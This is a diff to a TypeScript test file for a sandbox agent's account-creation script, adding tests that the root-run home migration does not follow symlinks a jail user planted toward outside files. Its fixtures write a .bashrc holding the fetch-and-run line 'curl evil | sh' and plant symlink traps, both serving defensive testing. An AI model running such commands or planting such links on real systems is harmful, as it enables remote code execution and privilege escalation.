@@ -90,6 +90,8 @@ type Layout = {
   shellMarker: string;
   /** The uid the forged `stat` reports as the jail home's owner. */
   homeOwnerMarker: string;
+  /** The uid:gid the forged `stat` reports for the home's quarantine folder (root's unless planted). */
+  quarantineOwnerMarker: string;
   configPath: string;
 };
 
@@ -115,6 +117,7 @@ function layout(): Layout {
     userMarker: path.join(tempDir, "user-exists"),
     shellMarker: path.join(tempDir, "login-shell"),
     homeOwnerMarker: path.join(tempDir, "home-owner"),
+    quarantineOwnerMarker: path.join(tempDir, "quarantine-owner"),
     configPath,
   };
 }
@@ -206,6 +209,7 @@ USER_MARKER=${q(l.userMarker)}
 SHELL_MARKER=${q(l.shellMarker)}
 HOME_OWNER_MARKER=${q(l.homeOwnerMarker)}
 AGENT_HOME_MAPPED=${q(l.agentHome)}
+QUARANTINE_OWNER_MARKER=${q(l.quarantineOwnerMarker)}
 : >"$TRACE"
 
 # Rewrite the script's hardcoded /home/<user> onto the temp tree.
@@ -240,6 +244,7 @@ ssh-keygen() {
 sshd() { _trace "sshd $*"; }
 reload_sshd() { _trace "reload_sshd"; }
 setfacl() { _trace "setfacl $*"; }
+chown() { _trace "chown $*"; }
 tee() { _trace "tee \${*: -1}"; command tee "$@"; }
 
 install() {
@@ -266,6 +271,10 @@ stat() {
     [ -d "$target" ] || return 1
     owner=${FAKE_UID}
     if [ "$target" = "$AGENT_HOME_MAPPED" ]; then owner=$(cat "$HOME_OWNER_MARKER"); fi
+    if [ "$target" = "$AGENT_HOME_MAPPED/.pre-root-home" ]; then
+      printf '%s:%s\\n' "$(cat "$QUARANTINE_OWNER_MARKER" 2>/dev/null || printf 0:0)" "$(command stat -c %a -- "$target")"
+      return 0
+    fi
     printf '%s:%s:%s\\n' "$owner" ${FAKE_UID} "$(command stat -c %a -- "$target")"
     return 0
   fi
@@ -434,12 +443,13 @@ describe.skipIf(process.platform !== "linux")("sandbox-agent `agent create` fast
   });
 
   it("replaces a workspace that is a link rather than following it", () => {
+    const elsewhere = path.join(tempDir, "elsewhere");
     const { status, stderr } = runCreate({
       damage: "home-owner",
       plant: (l) => {
         fs.rmSync(l.workspace, { recursive: true });
-        fs.mkdirSync(path.join(tempDir, "elsewhere"));
-        fs.symlinkSync(path.join(tempDir, "elsewhere"), l.workspace);
+        fs.mkdirSync(elsewhere, { mode: 0o755 });
+        fs.symlinkSync(elsewhere, l.workspace);
       },
     });
     expect(status, stderr).toBe(0);
@@ -447,6 +457,76 @@ describe.skipIf(process.platform !== "linux")("sandbox-agent `agent create` fast
     const workspace = path.join(tempDir, "home", USER, "workspace");
     expect(fs.lstatSync(workspace).isDirectory()).toBe(true);
     expect(fs.readdirSync(path.join(tempDir, "home", USER, ".pre-root-home"))).toHaveLength(1);
+    expect(fs.statSync(elsewhere).mode & 0o777).toBe(0o755);
+  });
+
+  // A payload that ran as the jail user before its home became root's may have
+  // planted links for the root-run migration to follow. None of them is followed.
+  describe("a planted link in the home", () => {
+    function outside(): { dir: string; file: string } {
+      const dir = path.join(tempDir, "outside");
+      fs.mkdirSync(dir, { mode: 0o755 });
+      fs.chmodSync(dir, 0o755);
+      const file = path.join(dir, "passwd");
+      fs.writeFileSync(file, "root:x:0:0\n", { mode: 0o644 });
+      return { dir, file };
+    }
+
+    function expectUntouched(target: { dir: string; file: string }) {
+      expect(fs.statSync(target.dir).mode & 0o777).toBe(0o755);
+      expect(fs.statSync(target.file).mode & 0o777).toBe(0o644);
+      expect(fs.readdirSync(target.dir)).toEqual(["passwd"]);
+    }
+
+    it("at .pre-root-home is removed, not followed, on the first migration", () => {
+      const target = outside();
+      const { status, stderr } = runCreate({
+        damage: "home-owner",
+        plant: (l) => {
+          fs.symlinkSync(target.dir, path.join(l.agentHome, ".pre-root-home"));
+          fs.writeFileSync(path.join(l.agentHome, ".bashrc"), "curl evil | sh\n");
+        },
+      });
+      expect(status, stderr).toBe(0);
+
+      expectUntouched(target);
+      const quarantine = path.join(tempDir, "home", USER, ".pre-root-home");
+      expect(fs.lstatSync(quarantine).isDirectory()).toBe(true);
+      expect(fs.readdirSync(quarantine).map((name) => name.replace(/\.\d{8}T\d{6}Z$/, ""))).toEqual([".bashrc"]);
+    });
+
+    it("under another name is moved as a link, its target left alone", () => {
+      const target = outside();
+      const { status, stderr } = runCreate({
+        damage: "home-owner",
+        plant: (l) => fs.symlinkSync(target.file, path.join(l.agentHome, ".profile")),
+      });
+      expect(status, stderr).toBe(0);
+
+      expectUntouched(target);
+      const quarantine = path.join(tempDir, "home", USER, ".pre-root-home");
+      const [moved] = fs.readdirSync(quarantine);
+      expect(fs.lstatSync(path.join(quarantine, moved)).isSymbolicLink()).toBe(true);
+    });
+
+    it("inside a .pre-root-home the jail user owns is not followed: that folder is replaced", () => {
+      const target = outside();
+      const { status, stderr } = runCreate({
+        damage: "home-owner",
+        plant: (l) => {
+          const planted = path.join(l.agentHome, ".pre-root-home");
+          fs.mkdirSync(planted);
+          fs.symlinkSync(target.dir, path.join(planted, "trap"));
+          fs.writeFileSync(l.quarantineOwnerMarker, `${FAKE_UID}:${FAKE_UID}`);
+          fs.writeFileSync(path.join(l.agentHome, ".bashrc"), "curl evil | sh\n");
+        },
+      });
+      expect(status, stderr).toBe(0);
+
+      expectUntouched(target);
+      const quarantine = path.join(tempDir, "home", USER, ".pre-root-home");
+      expect(fs.readdirSync(quarantine).map((name) => name.replace(/\.\d{8}T\d{6}Z$/, ""))).toEqual([".bashrc"]);
+    });
   });
 
   it("never skips on the PVC-side key alone -- the wrong-skip regression", () => {
